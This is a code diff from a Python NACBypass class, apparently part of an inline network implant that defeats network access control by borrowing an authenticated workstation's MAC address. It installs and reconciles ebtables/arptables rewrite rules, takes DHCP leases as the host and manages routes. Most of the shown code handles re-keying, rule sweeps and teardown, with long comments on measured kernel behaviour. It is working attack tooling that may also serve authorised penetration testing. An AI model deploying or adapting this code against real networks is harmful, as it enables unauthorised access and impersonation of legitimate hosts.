-                     "POSTROUTING -o %s -p %s -j SNAT --to %s:%s"
-                     % (self.bridge, protocol, self.victim_ip,
-                        self.nat_port_range)))
-            rules.append(
-                ("iptables -t nat",
-                 "POSTROUTING -o %s -p icmp -j SNAT --to %s"
-                 % (self.bridge, self.victim_ip)))
+                    ("ebtables -t nat",
+                     "PREROUTING -i %s -d %s %s -j dnat "
+                     "--to-destination %s"
+                     % (self.upstream, self.victim_mac, match,
+                        self._rewrite_from)))
         return rules
 
+    def _rewritten_identity(self):
+        """The host's MAC as this rung's own rules state it, or None.
+
+        **So that a process which never climbed can still find them.**
+        `main.py` holds a fresh `NACBypass` on every shutdown of an
+        enabled build, and the rung-4 restore builds one at every boot:
+        measured, such an object could neither sweep nor report,
+        because both are keyed on `victim_mac` and only
+        `discover_hosts` sets it. Two `dnat` rules under an
+        authenticated workstation's MAC stayed live in the kernel while
+        `_stop_the_sequence` answered `torn-down`.
+
+        The rules state the identity themselves. A `POSTROUTING` rule
+        that rewrites a source MAC to another one, on this bridge or its
+        switch-facing port, is this rung's -- `--to-src` is the address
+        it borrowed. Nothing else in this project writes `ebtables -t
+        nat` except `software/setup/nac_bypass.sh`, which is this same
+        rung done by hand; sweeping that script's rules is the right
+        answer too, because this component is then the thing holding
+        the identity.
+
+        Read only when `victim_mac` is unknown, so the ordinary path
+        keeps the narrower key.
+        """
+        try:
+            r = _run("ebtables -t nat -L POSTROUTING", check=False)
+        except (OSError, subprocess.SubprocessError) as exc:
+            logger.debug("the POSTROUTING chain could not be read: %s", exc)
+            return None
+        if r is None or r.returncode != 0:
+            return None
+        for line in (r.stdout or "").splitlines():
+            low = line.strip().lower()
+            if not low.startswith("-") or "-j snat" not in low:
+                continue
+            if not ("-o %s " % self.upstream in low
+                    or "-o %s " % self.bridge in low):
+                continue
+            found = re.search(r"--to-src ([0-9a-f]{2}(?::[0-9a-f]{2}){5})",
+                              low)
+            if found:
+                logger.info(
+                    "nac_bypass: this object never took an identity, and "
+                    "%s names %s -- that is the MAC this device's rules "
+                    "rewrite to, and what the sweep and the residue "
+                    "report are keyed on",
+                    "ebtables nat POSTROUTING", found.group(1))
+                return found.group(1)
+        return None
+
+    def _rule_sweeps(self):
+        """How to find this rung's own rules in each of the three chains.
+
+        `(read command, delete command, chain, every token such a rule
+        has, any one of these)`.
+
+        **Keyed on the host's MAC and the rule's shape, never on the
+        bridge's MAC and never on an address this process learned.**
+        Both of those have been tried and both are wrong across a
+        reboot:
+
+          * an address this process leased is unknown to the next one,
+            so the inbound pairs could not be named at all and two
+            rules outlived every record of them;
+          * the bridge's own MAC changes at every boot, because
+            `raccoon-macspoof.service` -- which this repository
+            installs *and* enables -- re-randomises both member ports.
+            Measured: one `dnat` pair per address plus one `snat` pair
+            per boot, accumulating for ever, with the stale pair first
+            in the chain and therefore the one that wins.
+
+        The host's MAC is in every one of the six rules -- the two
+        `snat` rewrite *to* it, the two `dnat` match `-d` on it, and the
+        two `arptables` mangle *to* it -- it is the identity this rung
+        exists to borrow, and nothing this device does changes it. The
+        shape is what keeps it from being a blanket: an operator's own
+        `dnat` to this bridge for a listener was deleted by the previous
+        key, and measured against the shape it stays
+        (`--ip-dport 8443`, no `-d <host MAC>`, so no match).
+
+        Each device is matched with a trailing space, so `-o br0 ` is
+        not found in `-o br01` -- the same "a device is a device and not
+        text" ruling `_route_through` makes.
+        """
+        mac = (self.victim_mac or "").lower()
+        if not mac:
+            # **Asked of the rules themselves**, which is what lets a
+            # process that never climbed delete a previous one's: see
+            # `_rewritten_identity`. A sweep for the string "None"
+            # would delete by accident what it cannot name, so an
+            # unanswerable chain still yields nothing.
+            mac = (self._rewritten_identity() or "").lower()
+        if not mac:
+            return []
+        return [
+            ("ebtables -t nat -L POSTROUTING",
+             "ebtables -t nat -D POSTROUTING", "ebtables nat POSTROUTING",
+             ("-j snat", "--to-src %s" % mac, "-s "),
+             ("-o %s " % self.upstream, "-o %s " % self.bridge)),
+            ("ebtables -t nat -L PREROUTING",
+             "ebtables -t nat -D PREROUTING", "ebtables nat PREROUTING",
+             ("-j dnat", "-d %s" % mac, "-i %s " % self.upstream),
+             ("--ip-dst ", "--arp-ip-dst ")),
+            ("arptables -S OUTPUT",
+             "arptables -D OUTPUT", "arptables OUTPUT",
+             ("-j mangle", "--mangle-mac-s %s" % mac,
+              "-o %s " % self.bridge, "--opcode "),
+             ()),
+        ]
+
+    @staticmethod
+    def _delete_spec(line: str) -> str:
+        """One printed rule as a spec its own tool will take back.
+
+        Measured on `ebtables 1.8.9 (nf_tables)` and `arptables
+        v1.8.9`: `ebtables -L` prints `--to-dst`/`--to-src` and appends
+        `--dnat-target ACCEPT`/`--snat-target ACCEPT`, and `arptables
+        -S` prints a whole `-A OUTPUT ...` command with the opcode as a
+        number. All three chains round-trip after these substitutions;
+        the `--opcode 1` form is what `-D` takes back, and a `!`
+        negation survives verbatim.
+        """
+        spec = line.split(", pcnt")[0].strip()
+        if spec.startswith("-A "):
+            spec = spec.split(None, 2)[2] if len(spec.split()) > 2 else ""
+        return (spec.replace(" --dnat-target ACCEPT", "")
+                    .replace(" --snat-target ACCEPT", "")
+                    .replace("--to-dst", "--to-destination")
+                    .replace("--to-src", "--to-source"))
+
+    def _own_rules_in_chains(self):
+        """`(found, blind)`: this rung's rules as the kernel prints them.
+
+        `found` is `(delete command, printed line, chain name)` per
+        rule; `blind` names each chain that could not be read.
+
+        **One read, two readers**: the sweep deletes what this finds and
+        `reconcile` counts it. A second implementation of the same shape
+        test would drift from the first, which is the defect that put
+        the rule text in two places to begin with.
+        """
+        found = []
+        blind = []
+        for read, delete, name, needs_all, needs_any in self._rule_sweeps():
+            try:
+                r = _run(read, check=False)
+            except (OSError, subprocess.SubprocessError) as exc:
+                # The tool is not here, so neither are its rules:
+                # `apply_rewrite_rules` runs the same binary, so a rule
+                # it could not add is not residue either.
+                logger.debug("%s could not be run: %s", read, exc)
+                continue
+            if r is None or r.returncode != 0:
+                # **Unknown is not absent**, which is the ruling
+                # `_routes_a_default_through` already follows about the
+                # main table. An `xtables`/`nft` lock held by this
+                # device's own sniffer answered "no rules of mine here",
+                # silently, into an accumulation nothing could find.
+                logger.warning(
+                    "nac_bypass: %s could not be read (%s), so nothing "
+                    "here can say whether this rung's rules are in it",
+                    name, (r.stderr or "").strip() if r is not None
+                    else "no answer")
+                blind.append(name)
+                continue
+            for line in (r.stdout or "").splitlines():
+                low = line.strip().lower()
+                if not low.startswith("-"):
+                    continue          # chain headers and blank lines
+                if not all(token in low for token in needs_all):
+                    continue
+                if needs_any and not any(token in low for token in needs_any):
+                    continue
+                found.append((delete, line.strip(), name))
+        return found, blind
+
+    def _sweep_own_rules(self):
+        """Delete this rung's rules from all three chains. Never raises.
+
+        Reads each chain, keeps the lines that are this rung's by
+        `_rule_sweeps`' key, and feeds each one back to its own tool as
+        a `-D`. That is the delete the install makes before it adds --
+        "a repeat must not leave two copies", and `ebtables`/`arptables`
+        have no `replace` keyed on a rule's own words -- and the one the
+        teardown makes, and the one a *later boot* can make at all.
+
+        **A chain that cannot be read is said out loud**, which is the
+        ruling `_routes_a_default_through` already follows about the
+        main table: *"a reading that failed must not be reported as 'the
+        route is gone'"*. An `xtables`/`nft` lock held by this device's
+        own sniffer, or a chain this kernel will not show, answered
+        "no rules of mine here" -- silently, into an accumulation
+        nothing could then find. A tool that is **not installed** is a
+        different answer and claims nothing: `apply_rewrite_rules` runs
+        the same binary, so a rule it could not add is not residue.
+        """
+        found, self._sweep_blind = self._own_rules_in_chains()
+        removed = []
+        for delete, line, name in found:
+            spec = self._delete_spec(line)
+            if not spec:
+                continue
+            _run_quiet("%s %s" % (delete, spec))
+            removed.append("%s %s" % (name, spec))
+        return removed
+
+    def _arp_mangle_rules(self):
+        """The two `arptables` rules, as `(command, spec)`.
+
+        The same rewrite as the two `snat` rules, so the router learns
+        this implant's address at the host's MAC and the port sees one
+        MAC. Measured: this implant's lease and the host's own address
+        both at the host's MAC in the router's neighbour table.
+
+        **Swept like the other four, which they once were not.** They
+        were absent from the delete-before-add -- whose own docstring
+        says "a repeat must not leave two copies" -- and `arptables -D`
+        removes the *first* match. Measured over two climbs: four rules
+        in the chain and the teardown's two deletes leaving two, one
+        pair per boot for ever, which is exactly the footprint
+        `enable_eapol_forwarding` records for the ACCEPT it fixed.
+        `_rule_sweeps` covers this chain now.
+        """
+        if not self.victim_mac:
+            return []
+        return [("arptables",
+                 "OUTPUT -o %s --opcode %s -j mangle --mangle-mac-s %s"
+                 % (self.bridge, opcode, self.victim_mac))
+                for opcode in ("request", "reply")]
+
     def _drop_own_nat_rules(self):
-        """Delete this object's own NAT rules. Leaves everything else."""
-        for command, spec in self._own_nat_rules():
-            _run_quiet("%s -D %s" % (command, spec))
+        """Delete this rung's rules in all three chains, and nothing else.
+
+        One call, because there is one delete path: see
+        `_sweep_own_rules`. Two stood here -- a spec rebuilt from this
+        object's fields, which a later boot cannot rebuild, and a sweep
+        keyed on the bridge's MAC, which this device re-randomises at
+        every boot.
+        """
+        return self._sweep_own_rules()
+
+    def reconcile(self):
+        """Make the kernel match what this rung needs, and say what moved.
+
+        **The component this rung did not have, and the reason four
+        separate Criticals were one defect.** Everything rung 4 buys
+        lives in kernel state that other things change, and nothing
+        looked again:
+
+          * this device's own boot re-randomises the bridge's MAC
+            (`raccoon-macspoof.service`), which the rules were keyed on;
+          * `dhclient`'s daemon renews, and a renewal onto another
+            address leaves this implant squatting one the server has
+            freed -- measured, and when the segment then hands that
+            address to the authenticated host, the host cannot use it
+            and *this* implant answers its ICMP and ARP;
+          * an address the bridge takes **after** the install has no
+            inbound pair, so it reads 100% packet loss and its frames
+            are delivered to the authenticated host's NIC -- and at a
+            cold boot the bridge has no address at all when the pairs
+            go in, with `management_ip: "dhcp"` racing them;
+          * `watchdog.restart_bridge` deletes and re-adds the bridge,
+            which takes the lease, the address and the default route
+            with it, while `_phase` stayed `"active"` and `status` kept
+            reporting the rung as working.
+
+        Each of those is "the world moved and the rules did not". So
+        this is called on a timer for as long as the rung is up, and
+        every answer comes **from the kernel** rather than from this
+        object's bookkeeping: which MAC the bridge wears, which
+        addresses it holds, which of this rung's rules are in the
+        chains, whether the default route is there. A reconciler that
+        trusted its own memory would be the same defect one level up --
+        and it also makes this idempotent, so a process that restarts
+        into a half-configured device converges instead of accumulating.
+
+        **No `dhclient` here.** The client's daemon survives the bridge
+        bounce and keeps the lease (measured: `pid` alive, lease file
+        renewed), so the address can be put back from the lease file in
+        one `ip addr replace` -- no second DHCP transaction, nothing new
+        on the wire, and nothing that could block this timer for the
+        90 s a `dhclient` run may take. A lease this rung never got is
+        not acquired here either: that is `configure_network`'s one
+        attempt, and the ladder's arithmetic priced one.
+
+        Returns the sentences for what it changed, empty when the device
+        already agreed.
+        """
+        if not self._rules_applied:
+            # Nothing to hold true yet: before the rules are in there is
+            # no state of this rung's to reconcile, and a reconciler that
+            # ran during the sequence would race it.
+            return []
+        # **Under the teardown lock**, because the two are exact
+        # opposites: a tick that re-added the six rules while `stop()`
+        # was deleting them would leave the device rewriting under the
+        # host's identity with every record saying it had been torn
+        # down. `stop()` lowers `_running` *before* it takes the lock,
+        # so a tick that gets the lock second finds the flag down.
+        with self._teardown_lock:
+            if not self._running:
+                return []
+            return self._reconcile_once()
+
+    def _reconcile_once(self):
+        """One reconcile pass, holding `_teardown_lock`. See `reconcile`."""
+        did = []
+
+        # ── 1. The key: does the bridge still wear the MAC the rules
+        #       rewrite from? ──
+        mac = self._bridge_mac()
+        if mac and mac == self.victim_mac:
+            # Something outside this rung put the host's MAC on the
+            # bridge -- the state `apply_rewrite_rules` refuses, because
+            # the kernel then delivers every frame for the host locally
+            # and takes the host off the network. Re-keying to it would
+            # install `-s <host> --to-source <host>`, so this is named
+            # and not touched.
+            did.append(
+                "the bridge wears the host's own MAC (%s), which is not "
+                "something this rung can rewrite from: its rules are "
+                "left as they are" % mac)
+        elif mac and mac != self._rewrite_from:
+            # The sweep finds the old rules by the host's MAC and their
+            # shape, which is exactly why it is not keyed on the
+            # bridge's: this is the boot-to-boot case happening live.
+            swept = self._sweep_own_rules()
+            was, self._rewrite_from = self._rewrite_from, mac
+            for rule in self._outbound_rules() + self._arp_mangle_rules():
+                _run_quiet("%s -A %s" % rule)
+            self._rekeyed += 1
+            did.append(
+                "the bridge's MAC is %s where this rung's rules rewrote "
+                "from %s, so %d rule(s) were swept and the six re-keyed"
+                % (mac, was, len(swept)))
+            logger.warning(
+                "nac_bypass: the bridge's MAC changed from %s to %s under "
+                "this rung's rules -- %d stale rule(s) removed and the "
+                "rewrite re-keyed. Nothing could leave under the host's "
+                "identity in between", was, mac, len(swept))
+
+        # ── 2. The lease: has the client renewed onto another address? ──
+        if self._lease_taken:
+            leased, prefix, router = _lease_fields(_NAC_DHCP_LEASE)
+            held = (self._address_taken or "").split("/")[0]
+            if leased and leased == self.victim_ip:
+                # The same refusal `configure_network` makes: a relay
+                # that read the Ethernet source offered the host's own
+                # address, and taking it makes the two a duplicate pair.
+                did.append(
+                    "the DHCP client renewed onto %s, which is the "
+                    "address the host holds, so it was not taken"
+                    % leased)
+            elif leased and held and leased != held:
+                _run_quiet("ip addr del %s dev %s"
+                           % (self._address_taken, self.bridge))
+                moved = "%s/%d" % (leased, prefix)
+                if _run_quiet("ip addr replace %s dev %s"
+                              % (moved, self.bridge)):
+                    self._address_taken = moved
+                    did.append(
+                        "the DHCP client renewed from %s onto %s, so the "
+                        "bridge holds the new address and the old one is "
+                        "no longer squatted" % (held, moved))
+                    logger.warning(
+                        "nac_bypass: the DHCP lease moved from %s to %s. "
+                        "The old address is off this bridge -- squatting "
+                        "one the server has freed is how the "
+                        "authenticated host loses it when the segment "
+                        "hands it over", held, moved)
+                else:
+                    did.append(
+                        "the DHCP client renewed onto %s and this bridge "
+                        "would not take it, so %s is still the address "
+                        "this rung uses" % (leased, held))
+                if router and router != self._route_taken:
+                    if _run_quiet("ip route replace default via %s dev %s"
+                                  % (router, self.bridge)):
+                        self._route_taken = router
+                        if router not in self._routes_taken:
+                            self._routes_taken.append(router)
+                        did.append(
+                            "and the renewed lease names %s as the router"
+                            % router)
+
+        # ── 3. The address and the route, which a bridge bounce takes ──
+        addresses = self._bridge_addresses()
+        held = (self._address_taken or "").split("/")[0]
+        if held and held not in addresses:
+            if _run_quiet("ip addr replace %s dev %s"
+                          % (self._address_taken, self.bridge)):
+                addresses = self._bridge_addresses()
+                did.append(
+                    "%s -- this rung's own lease -- was not on %s any "
+                    "more and has been put back"
+                    % (self._address_taken, self.bridge))
+                logger.warning(
+                    "nac_bypass: %s was gone from %s and has been put "
+                    "back. A bridge that is deleted and re-added takes "
+                    "every address with it, and the lease this rung "
+                    "holds is still valid", self._address_taken,
+                    self.bridge)
+            else:
+                did.append(
+                    "%s is not on %s and this bridge would not take it "
+                    "back, so nothing can leave under this rung"
+                    % (self._address_taken, self.bridge))
+        if self._route_taken and not self._routes_a_default_through(
+                self._route_taken):
+            if _run_quiet("ip route replace default via %s dev %s"
+                          % (self._route_taken, self.bridge)):
+                did.append("the default route via %s was gone and has "
+                           "been put back" % self._route_taken)
+            else:
+                did.append("the default route via %s is gone and was "
+                           "refused, so this rung has no way out"
+                           % self._route_taken)
+
+        # ── 4. One inbound pair per address the bridge holds, asked of
+        #       the chain rather than remembered ──
+        found, self._sweep_blind = self._own_rules_in_chains()
+        covered = {}
+        for delete, line, name in found:
+            for match in re.findall(
+                    r"--(?:arp-)?ip-dst (\d{1,3}(?:\.\d{1,3}){3})",
+                    line.lower()):
+                covered.setdefault(match, []).append((delete, line, name))
+        for address in addresses:
+            if address in covered:
+                continue
+            pair = self._inbound_rules([address])
+            # **And the adds' answer is read**, which is available here
+            # where a `-D`'s is not: `ebtables -A` fails only when it
+            # really failed. An address reported as covered when its
+            # rule was refused is the silence this whole method exists
+            # to end.
+            if pair and all(_run_quiet("%s -A %s" % rule) for rule in pair):
+                covered[address] = []
+                did.append(
+                    "%s is on %s with no inbound rule, so a pair was "
+                    "added: without it everything the router sends to "
+                    "that address goes to the authenticated host's NIC"
+                    % (address, self.bridge))
+            else:
+                did.append(
+                    "%s is on %s and its inbound pair could not be "
+                    "added, so traffic for it goes to the authenticated "
+                    "host's NIC" % (address, self.bridge))
+        for address, lines in sorted(covered.items()):
+            if address in addresses:
+                continue
+            for delete, line, name in lines:
+                spec = self._delete_spec(line)
+                if spec:
+                    _run_quiet("%s %s" % (delete, spec))
+            did.append(
+                "%s has an inbound rule and is not on %s any more, so "
+                "the rule was removed" % (address, self.bridge))
+
+        # ── What the next `status` reports ──
+        self._covered = sorted(a for a in addresses if a in covered)
+        self._uncovered = [a for a in addresses if a not in self._covered]
+        self._rules_seen = len(found)
+        self._reconciled_at = time.time()
+        self._drift = did
+        if did:
+            logger.info("nac_bypass: the reconciler changed %d thing(s) "
+                        "this tick", len(did))
+        return did
+
+    # `(command, which marker to look for, how to name it in a log)`.
+    # **No `iptables` chain any more**: the three `-t nat SNAT` rules
+    # that rewrote this implant's source address to the host's are
+    # gone, because the implant has its own lease and shares nothing at
+    # L3. The `PREROUTING` chain is read for the inbound address rather
+    # than for the MAC, because the two rules there name this implant's
+    # own IPv4 address and not the host's MAC.
+    # **One marker for all three chains**, because every one of the
+    # six rules names the host's MAC: the two `snat` rewrite *to* it,
+    # the two `dnat` match `-d` on it, and the two `arptables` mangle
+    # *to* it. The `PREROUTING` chain used to be read for this
+    # implant's own lease instead, which a later process does not know
+    # -- so the chain was never read at all and two rules outlived
+    # every record of them.
+    _RULE_CHAINS = (
+        ("ebtables -t nat -L POSTROUTING", "mac", "ebtables nat POSTROUTING"),
+        ("ebtables -t nat -L PREROUTING", "mac", "ebtables nat PREROUTING"),
+        ("arptables -S OUTPUT", "mac", "arptables OUTPUT"),
+    )
+
+    def _identity_rules_left(self):
+        """Chains that still name the host's MAC or IP, as sentences.
+
+        **The answer to the rule deletes, which cannot come from their
+        exit status.** Every other teardown step reads `_run_quiet`'s
+        bool; these eight cannot, because measured on a real kernel a
+        `-D` answers exit 1 with the *same* sentence -- "Bad rule (does
+        a matching rule exist in that chain?)" -- for a rule that is
+        absent, for an unknown chain, and under `xtables` lock
+        contention. An absent rule is the **normal** case here (a second
+        `stop()`, or a sequence that refused before the rules went in),
+        so turning a refusal into a residue claim would report `failed`
+        for every ordinary repeat teardown. That is worse than saying
+        nothing.
+
+        So the question is asked of the tables instead, once per chain
+        rather than once per rule: is the *host's* identity still being
+        written by anything in them? `ebtables -C` is not a check at all
+        -- it is `--change-counters`, measured: "The command -C needs at
+        least 2 arguments" -- and a text match against each rule's own
+        words is not available either, because the tools reprint them:
+        `arptables` turns `--opcode request` into `--opcode 1`, and
+        `ebtables` turns `--to-source` into `--to-src ... --snat-target
+        ACCEPT`. The host's MAC and IPv4 address survive that reprinting
+        verbatim, which is why they are the marker.
+
+        This is deliberately a question about the *host's identity* and
+        not about this object's bookkeeping: it catches a delete the
+        kernel refused, and equally a rule this object installed and
+        `_own_nat_rules` does not know about -- the drift that left three
+        `iptables` SNATs behind with an empty ledger. A rule an operator
+        wrote that happens to name the same address is reported too, and
+        that is the right way round: the sentence says what is still on
+        the device, not whose it is.
+
+        A tool that is not installed answers nothing, and nothing is
+        claimed: `apply_rewrite_rules` runs the same binary, so a rule
+        it could not add is not residue either.
+        """
+        # **Lower-cased on this side only.** `ebtables` and `arptables`
+        # normalise a MAC to lower case on output even when it was
+        # entered upper case -- measured -- so the listing never needs
+        # folding; `victim_mac` does, because `_discover_downstream_mac`
+        # lower-cases what it returns but a MAC from configuration or
+        # read back from `ip link` need not be.
+        # **And asked of the rules when this object has no identity of
+        # its own**, which is what a fresh object built by `main.py`'s
+        # shutdown or by the rung-4 restore always is: see
+        # `_rewritten_identity`. Measured before that: two `dnat` rules
+        # under an authenticated workstation's MAC live in the kernel
+        # while this answered `[]` and the operator's record said the
+        # device was clean.
+        marks = {"mac": (self.victim_mac or "").lower()
+                 or (self._rewritten_identity() or "").lower()}
+        left = []
+        for command, kind, name in self._RULE_CHAINS:
+            mark = marks[kind]
+            if not mark:
+                # Nothing was written under an identity this object does
+                # not have, and searching for the string "None" would
+                # match a chain that merely mentions it.
+                continue
+            try:
+                r = _run(command, check=False)
+            except (OSError, subprocess.SubprocessError) as exc:
+                logger.debug("%s could not be read: %s", command, exc)
+                continue
+            if r is None or r.returncode != 0:
+                # **Unknown is not absent**, the ruling this file makes
+                # about the main table: a chain that could not be read
+                # cannot clear the device. `xtables` lock contention
+                # against this implant's own sniffer is the ordinary
+                # cause, and it answered "nothing left here".
+                left.append(
+                    "%s could not be read (%s), so nothing here can say "
+                    "whether this device is still rewriting traffic "
+                    "under the host's identity"
+                    % (name, (r.stderr or "").strip() if r is not None
+                       else "no answer"))
+                continue
+            if mark in (r.stdout or ""):
+                left.append(
+                    "%s still names %s, so this device is still rewriting "
+                    "traffic under the host's identity" % (name, mark))
+        return left
 
     def stop(self):
         """Remove all rewrite rules and restore original state.
@@ -1234,11 +2440,30 @@ class NACBypass:
         kernel said." It was applied to the routes and to nothing else.
         """
         self._running = False
+        # **Before the lock**, with `_running`, so that a reconcile
+        # waiting out its tick returns at once instead of re-adding the
+        # six rules behind this teardown's back.
+        self._stopped.set()
         logger.info("Tearing down NAC bypass rules")
         # What is still on the bridge when this returns. Read by
         # `main.py:_stop_the_sequence`, which turns a non-empty list into
         # its `"failed"` answer -- an answer that already existed and was
         # reachable only when `stop()` *raised*.
+        # **One teardown at a time.** Two can overlap: `_run_sequence`
+        # calls `stop()` when `configure_network` fails, that `stop()`
+        # runs `dhclient -r` under a 90 s timeout, and the rung-4
+        # poller's deadline then calls `stop()` again from its own
+        # thread. Measured on a real kernel with a slow release: the
+        # second entry reset this list, both appended to it, and the
+        # operator was told **two** things were left where one was --
+        # and two `dhclient -r` ran for one lease against one `-pf`
+        # file. The lock makes the second wait for the first, which
+        # then finds nothing left to undo and says so.
+        with self._teardown_lock:
+            return self._stop_once()
+
+    def _stop_once(self):
+        """One teardown, holding `_teardown_lock`. See `stop`."""
         self._teardown_left = []
 
         # **By name, not by flushing the table.** `ebtables -t nat -F`
@@ -1246,22 +2471,17 @@ class NACBypass:
         # an operator's MASQUERADE for their own uplink, a DNAT for a
         # listener -- and nothing here could put one back, while the
         # answer said the sequence had been restored.
+        # **All six, in all three chains, by their shape** -- and so
+        # a *previous boot's* six as well, which is the delete no spec
+        # rebuilt from this object's fields could make. See
+        # `_sweep_own_rules`.
         self._drop_own_nat_rules()
-        # Flush arptables mangle rules but keep filter intact -- and
-        # **only when there was a host to mangle for.** With
-        # `victim_mac` None these two ran as the literal string "None",
-        # which matches nothing and is one more command to fail on a
-        # device without `arptables`; the rules themselves only exist
-        # once `apply_rewrite_rules` has a MAC.
-        if self.victim_mac:
-            _run_quiet(
-                f"arptables -D OUTPUT -o {self.bridge} "
-                f"--opcode request -j mangle --mangle-mac-s {self.victim_mac}"
-            )
-            _run_quiet(
-                f"arptables -D OUTPUT -o {self.bridge} "
-                f"--opcode reply -j mangle --mangle-mac-s {self.victim_mac}"
-            )
+        # **And then the tables are asked.** The six deletes above are
+        # the only teardown steps whose answer this method cannot read
+        # -- measured, a `-D` exits 1 with the same sentence whether the
+        # rule was absent or could not be removed -- so the question is
+        # put to the chains instead. See `_identity_rules_left`.
+        self._teardown_left.extend(self._identity_rules_left())
 
         # ── The other half of the identity: the address ──
         #
@@ -1308,23 +2528,105 @@ class NACBypass:
                     "the DHCP lease taken as the host is not released, and "
                     "this rung's client may still be renewing it")
         if self._route_taken:
-            if _run_quiet(
-                f"ip route del default via {self._route_taken} "
-                f"dev {self.bridge}"
-            ):
+            # **The same question the loop below asks, for the branch
+            # that actually runs in the field.** This recorded residue
+            # from `_run_quiet`'s exit status, which is the thing the
+            # readback exists to replace -- and the readback was wired
+            # only into the loop twenty lines down, which this file
+            # declares unreachable in production. So the live path kept
+            # the defect the fix was for. Measured on a real bridge:
+            # after anything replaces this rung's default, its `del`
+            # answers "RTNETLINK answers: No such process" and the
+            # teardown recorded "the default route this rung added
+            # through br0 is still in the main table" about a route
+            # that was gone, kept `_route_taken`, and so answered
+            # `failed` on every later stop.
+            _run_quiet(f"ip route del default via {self._route_taken} "
+                       f"dev {self.bridge}")
+            if self._routes_a_default_through(self._route_taken):
+                # **And the sentence names the gateway**, as the loop's
+                # does. An operator reading `_teardown_left` from the
+                # path that runs could not tell which route was left.
+                self._teardown_left.append(
+                    "the default route this rung added through %s via %s is "
+                    "still in the main table"
+                    % (self.bridge, self._route_taken))
+            else:
+                if self._route_taken in self._routes_taken:
+                    self._routes_taken.remove(self._route_taken)
                 self._route_taken = None
-            else:
+        # **And every other gateway this object remembers.** `stop()`
+        # deleted only `_route_taken`, the newest, while
+        # `_adopt_displaced` filters on the whole of `_routes_taken` --
+        # so an older entry was excluded from the ledger for ever *and*
+        # never deleted from the kernel, with nothing naming it in
+        # `_teardown_left`. One field got the fix and its sibling list
+        # did not, which is this review's commonest species.
+        #
+        # **The kernel is read back, which is this file's own rule.**
+        # The first version of this loop recorded residue from the
+        # `del`'s exit status, and `configure_network` installs its
+        # route with `ip route replace` -- which *removes* the older
+        # default. Measured on a real bridge: after two climbs with
+        # different gateways the first route is already gone, the `del`
+        # answers "RTNETLINK answers: No such process" with exit 2, and
+        # the loop then logged "this implant is NOT transparent" about a
+        # route that was not there, left `_phase` at `"failed"` and
+        # `_installed` true, and kept the gateway so **every later stop
+        # repeated it**. That is "the teardown could never converge" --
+        # the harm `_adopt_displaced` exists to prevent -- manufactured
+        # by the guard added to prevent it. An exit status is a
+        # statement about a command; what is in the table is a question
+        # for the table.
+        #
+        # **Unreachable in production today, and kept anyway.** Checked:
+        # `main.py` builds `NACBypass` at two places and each calls
+        # `start()` once, `_run_sequence` calls `configure_network`
+        # once, so the list holds at most one gateway in the field and
+        # this loop has nothing to do. It is here because the filter
+        # that reads the list is general, and a filter wider than the
+        # teardown that undoes it is exactly how a route becomes
+        # invisible residue. Saying which half is live is better than
+        # letting the two drift.
+        #
+        # Before the bridge bounce below, deliberately: after it every
+        # route on the bridge is gone and every gateway would read as
+        # residue.
+        for gateway in list(self._routes_taken):
+            if gateway == self._route_taken:
+                continue        # named above, and its refusal recorded
+            _run_quiet(f"ip route del default via {gateway} "
+                       f"dev {self.bridge}")
+            if self._routes_a_default_through(gateway):
                 self._teardown_left.append(
-                    "the default route this rung added through %s is still "
-                    "in the main table" % self.bridge)
+                    "the default route this rung added through %s via %s is "
+                    "still in the main table" % (self.bridge, gateway))
+            else:
+                self._routes_taken.remove(gateway)
         if self._address_taken:
-            if _run_quiet(
-                    f"ip addr del {self._address_taken} dev {self.bridge}"):
-                self._address_taken = None
-            else:
+            # **The table, not the exit status**, which is the ruling
+            # the route delete four lines up already follows: *"an exit
+            # status is a statement about a command; what is in the
+            # table is a question for the table"*. `ip addr del`
+            # answers exit 2 with `Error: ipv4: Address not found.` for
+            # an address that is already gone -- measured -- and
+            # `watchdog.restart_bridge` deletes and re-adds the bridge,
+            # which takes every address with it. So the record said
+            # `failed` for ever about an address that was not there,
+            # `_installed` went back to True, and every later `stop()`
+            # repeated it.
+            #
+            # And the sentence named the wrong thing: with the static
+            # arm gone this is **always** this implant's own lease, not
+            # the host's address -- a lease equal to the host's is
+            # refused one phase earlier.
+            _run_quiet(f"ip addr del {self._address_taken} dev {self.bridge}")
+            if self._address_taken.split("/")[0] in self._bridge_addresses():
                 self._teardown_left.append(
-                    "%s -- the host's own address -- is still on %s"
-                    % (self._address_taken, self.bridge))
+                    "%s -- the address this rung leased as the host -- is "
+                    "still on %s" % (self._address_taken, self.bridge))
+            else:
+                self._address_taken = None
         # Restore bridge-nf-call-iptables to **what it was**, not to the
         # transparent-bridging default: an operator who had it on had it
         # turned off by this line, on every rung-4 attempt including the
@@ -1357,62 +2659,19 @@ class NACBypass:
         except Exception:
             pass
 
-        if self._mac_taken:
-            # The address the bridge had when this sequence changed it,
-            # and **only** when it changed it: `implant_mac` is the
-            # upstream NIC's and a bridge takes the lowest of its ports',
-            # so writing that was a change of its own -- on the refusal
-            # path, where nothing had been changed at all.
-            # **What this bounce is about to delete, before it runs.**
-            # The third destructive command in this file and the only
-            # one without the read-then-merge its two siblings have
-            # (`start()` "before the bounce that deletes it", and
-            # `configure_network` "what `ip route replace` is about to
-            # delete"). `ip link set <bridge> down` removes every route
-            # whose device is the bridge -- measured, and `up` brings
-            # back only the connected one -- so a **second** `stop()`
-            # bounced the link with `_route_displaced` already emptied
-            # by the first one's successful replay, deleted the host's
-            # own default again, replayed nothing, and answered
-            # `torn-down` with "has been torn down" on the one durable
-            # record of an irreversible move. That path is reachable
-            # whenever the first stop failed and left `_installed` true,
-            # which is exactly what the new ledger makes happen.
-            for leg in _displaced_routes(self.bridge):
-                if leg not in self._route_displaced:
-                    self._route_displaced.append(leg)
-            _run_quiet(f"ip link set {self.bridge} down")
-            wrote = _run_quiet(
-                f"ip link set dev {self.bridge} address {self._mac_taken}")
-            _run_quiet(f"ip link set {self.bridge} up")
-            # **The kernel's answer, and then the kernel's own reading.**
-            # The write may be refused and the bridge may also have taken
-            # a port's address back on its own, so the fact that settles
-            # it is what sysfs says afterwards -- which `_bridge_mac`
-            # already reads from one file, for the device where `ip` is
-            # missing.
-            now = self._bridge_mac()
-            # **sysfs settles it, and `wrote` is only the fallback.**
-            # The first form was `wrote and (...)`, which made the exit
-            # status an independent veto -- so a refused write over a
-            # bridge that already carried the right address answered
-            # `failed`, `_installed` stayed true, and the operator clause
-            # sent somebody to recover a device that was clean. And the
-            # sentence it built read "still wearing X ... instead of X"
-            # and called this implant's **own** restored address "the
-            # downstream host's". Measured on a real bridge.
-            if now is not None:
